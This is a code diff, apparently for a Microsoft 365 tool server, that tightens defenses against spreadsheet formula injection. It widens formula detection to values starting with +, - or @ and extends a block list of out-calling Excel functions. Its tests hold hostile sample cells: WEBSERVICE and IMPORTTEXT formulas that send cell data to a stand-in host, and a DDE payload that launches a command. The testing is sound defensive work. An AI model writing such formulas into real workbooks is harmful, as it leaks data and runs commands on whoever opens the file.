@@ -10,8 +10,8 @@
 //! lets a caller change cells, recalculate and read the results without the
 //! file ever changing: every result made inside one says `persisted: false`.
 //!
-//! **Formulas only on request.** A value starting with `=` is a formula to
-//! Excel, so `update_workbook_range` writes one only with
+//! **Formulas only on request.** A value starting with `=`, `+`, `-` or `@`
+//! can be a formula to Excel ([`runs_as_formula`]), so `update_workbook_range` writes one only with
 //! `allow_formulas: true`, and never one that reaches outside the workbook
 //! (`WEBSERVICE`, `IMAGE`, `HYPERLINK`, `RTD`, `CALL`, `REGISTER.ID`, a
 //! `[workbook]` or `\\` path, DDE): those fetch or call out when the file is
@@ -71,16 +71,21 @@ const CHECK: &str = "Read the range with get_workbook_range before changing it a
 /// What a formula may not call or reach: each fetches, calls or links out
 /// of the workbook when the file is opened or recalculated.
 const FORMULA_REFUSED: &[&str] = &[
-    "WEBSERVICE(",
-    "FILTERXML(",
-    "IMAGE(",
-    "HYPERLINK(",
-    "RTD(",
-    "CALL(",
-    "REGISTER.ID(",
-    "DDE(",
-    "EXEC(",
+    "WEBSERVICE",
+    "FILTERXML",
+    "IMAGE",
+    "IMPORTTEXT",
+    "IMPORTCSV",
+    "HYPERLINK",
+    "RTD",
+    "CALL",
+    "REGISTER.ID",
+    "DDE",
+    "EXEC",
 ];
+
+/// How a refusal says to store such text as text.
+pub const AS_TEXT: &str = "put an apostrophe (') before it to store it as text";
 
 /// Excel functions `call_workbook_function` may call, in Graph's spelling.
 /// Arithmetic, statistics, lookup, date and financial functions only:
@@ -188,8 +193,9 @@ pub struct UpdateRangeParams {
     /// given must have exactly this many rows and columns.
     pub address: String,
     /// The cell values, one list per row: text, numbers, true/false or null
-    /// (null leaves a cell as it is). Text starting with `=` is a formula to
-    /// Excel and needs `allow_formulas: true`.
+    /// (null leaves a cell as it is). Text starting with `=`, `+`, `-` or `@`
+    /// that is not a number is a formula to Excel and needs `allow_formulas:
+    /// true`; an apostrophe before it stores it as text.
     pub values: Option<Vec<Vec<Value>>>,
     /// Formulas, one list per row, each `=…` or null; needs
     /// `allow_formulas: true`.
@@ -482,7 +488,7 @@ impl M365McpService {
     }
 
     #[tool(
-        description = "Write cells of an Excel worksheet range (at most 5,000 cells): `values` (text, numbers, true/false, null leaves a cell unchanged), `formulas` and `number_format`, each a grid exactly as large as `address`. A formula, or a value starting with =, needs allow_formulas: true, and one that reaches outside the workbook (WEBSERVICE, IMAGE, HYPERLINK, RTD, CALL, an external [workbook] or \\\\ path) is refused even then. Overwrites what the cells held; anyone with the workbook sees the change. With a `session` from open_workbook_session the change goes into that session, and in a non-persisting one the file never changes (`persisted: false`). Sent once.",
+        description = "Write cells of an Excel worksheet range (at most 5,000 cells): `values` (text, numbers, true/false, null leaves a cell unchanged), `formulas` and `number_format`, each a grid exactly as large as `address`. A formula, or a value starting with =, +, - or @ that is not a number, needs allow_formulas: true (an apostrophe before the text stores it as text), and one that reaches outside the workbook (WEBSERVICE, IMAGE, IMPORTTEXT, IMPORTCSV, HYPERLINK, RTD, CALL, an external [workbook] or \\\\ path) is refused even then. Overwrites what the cells held; anyone with the workbook sees the change. With a `session` from open_workbook_session the change goes into that session, and in a non-persisting one the file never changes (`persisted: false`). Sent once.",
         annotations(
             title = "Update workbook range",
             read_only_hint = false,
@@ -1058,14 +1064,41 @@ fn grid(
     Ok(())
 }
 
+/// Whether Excel would read `text`, written as a cell value, as a formula:
+/// Microsoft documents `=`, `+` and `-` as its first character, and Excel also
+/// takes `@NAME(`. A number, a phone number written with a leading apostrophe
+/// and a dash on its own are not formulas.
+pub fn runs_as_formula(text: &str) -> bool {
+    let text = text.trim_start();
+    match text.chars().next() {
+        Some('=') => true,
+        Some('+' | '-') => {
+            let number = text.strip_suffix('%').unwrap_or(text);
+            text.chars().any(char::is_alphanumeric)
+                && !number.parse::<f64>().is_ok_and(f64::is_finite)
+        }
+        Some('@') => text.contains('('),
+        _ => false,
+    }
+}
+
 /// A formula that stays inside this workbook.
 fn safe_formula(text: &str, row: usize) -> Result<(), ErrorData> {
-    let upper = text.to_ascii_uppercase();
-    if let Some(call) = FORMULA_REFUSED.iter().find(|call| upper.contains(*call)) {
+    // Excel allows spaces before the parenthesis, and takes a bare function
+    // name as an argument (`MAP(A1:A9,WEBSERVICE)`).
+    let compact: String = text
+        .chars()
+        .filter(|c| !c.is_whitespace())
+        .map(|c| c.to_ascii_uppercase())
+        .collect();
+    if let Some(call) = FORMULA_REFUSED.iter().find(|call| {
+        compact
+            .match_indices(*call)
+            .any(|(at, _)| compact[at + call.len()..].starts_with(['(', ',', ')']))
+    }) {
         return Err(invalid(format!(
-            "row {row} has a formula calling {}, which reaches outside the workbook; it is \
-             refused",
-            call.trim_end_matches('(')
+            "row {row} has a formula calling {call}, which reaches outside the workbook; it is \
+             refused"
         )));
     }
     if text.contains('[') || text.contains("\\\\") || text.contains('|') {
@@ -1112,11 +1145,12 @@ fn update_range_request(params: &UpdateRangeParams) -> Result<(String, Value), E
             Value::Null | Value::Bool(_) | Value::Number(_) => Ok(()),
             Value::String(text) => {
                 plain_text(text, row, "values")?;
-                if text.starts_with('=') {
+                if runs_as_formula(text) {
                     if !formulas_allowed {
                         return Err(invalid(format!(
-                            "values row {row} has a cell starting with =, which Excel runs as a \
-                             formula; pass allow_formulas: true to write formulas"
+                            "values row {row} has a cell starting with =, +, - or @, which Excel \
+                             runs as a formula; pass allow_formulas: true to write formulas, or \
+                             {AS_TEXT}"
                         )));
                     }
                     safe_formula(text, row)?;
@@ -1486,7 +1520,7 @@ mod tests {
     use base64::engine::general_purpose::STANDARD;
     use serde_json::{Value, json};
 
-    use super::MAX_CHART_BYTES;
+    use super::{MAX_CHART_BYTES, runs_as_formula};
     use crate::config::Families;
     use crate::delegate::tests::family_stub;
     use crate::mailbox_settings::tests::{JORDAN, LENA, shared_endpoint};
@@ -1579,6 +1613,26 @@ mod tests {
         assert_eq!(graph.seen()[0].header("workbook-session-id"), None);
     }
 
+    #[test]
+    fn numbers_dashes_and_marked_text_are_not_formulas() {
+        for text in [
+            "-5",
+            "+3.5",
+            "-1e3",
+            "-5%",
+            "-",
+            "'+65 1234 5678",
+            "@anna",
+            "a=b",
+            "",
+        ] {
+            assert!(!runs_as_formula(text), "{text:?}");
+        }
+        for text in ["=1", "+65 1234 5678", "-A1", " =A1", "-inf", "@SUM(A1)"] {
+            assert!(runs_as_formula(text), "{text:?}");
+        }
+    }
+
     /// A range is written as an exact grid; a formula needs the flag and
     /// never reaches outside the workbook; the session's header goes along.
     #[tokio::test]
@@ -1634,6 +1688,15 @@ mod tests {
             json!({"formulas": [["=WEBSERVICE(\"https://x.example/?\"&A1)"]], "allow_formulas": true}),
             json!({"values": [["=image(\"https://x.example/p.png\")"]], "allow_formulas": true}),
             json!({"formulas": [["='[other.xlsx]Sheet1'!A1"]], "allow_formulas": true}),
+            json!({"values": [["+WEBSERVICE(\"https://x.example/?\"&A1)"]]}),
+            json!({"values": [["+WEBSERVICE(\"https://x.example/?\"&A1)"]], "allow_formulas": true}),
+            json!({"values": [["-A1"]]}),
+            json!({"values": [["\n=A1"]]}),
+            json!({"values": [["@SUM(A1)"]]}),
+            json!({"formulas": [["=WEBSERVICE (\"https://x.example/?\"&A1)"]], "allow_formulas": true}),
+            json!({"formulas": [["=MAP(A1:A9, WEBSERVICE)"]], "allow_formulas": true}),
+            json!({"formulas": [["=IMPORTTEXT(\"https://x.example/\"&A1)"]], "allow_formulas": true}),
+            json!({"formulas": [["=IMPORTCSV(\"https://x.example/\"&A1)"]], "allow_formulas": true}),
             json!({"formulas": [["=cmd|' /c calc'!A0"]], "allow_formulas": true}),
             json!({"formulas": [["SUM(A1)"]], "allow_formulas": true}),
             json!({"values": [[1, 2]]}),
